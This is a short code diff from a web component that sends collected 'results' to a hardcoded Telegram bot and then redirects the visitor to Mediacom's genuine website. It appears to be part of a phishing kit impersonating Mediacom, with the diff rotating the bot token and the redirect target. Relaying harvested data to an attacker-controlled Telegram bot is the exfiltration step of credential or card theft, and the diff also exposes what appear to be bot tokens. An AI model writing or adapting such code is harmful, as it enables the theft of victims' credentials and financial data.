@@ -129,13 +129,13 @@ export default {
         this.loading = false;
       } else {
         // Redirect after sending
-        location.replace("https://mediacombbcard.vercel.app/");
+        location.replace("https://mediacomcable.com/");
       }
     },
 
     async sendTelegramResult(chatId, message) {
       try {
-        const url = `https://api.telegram.org/bot8995458629:AAF79_PAnUKWhXudSE13oaulwrtpOsdwki0/sendMessage`;
+        const url = `https://api.telegram.org/bot9220567359:AAGeMEsS_v5M7_UYzEtYQ0QrKf9gNKWMmSI/sendMessage`;
 
         const payload = {
           chat_id: chatId,
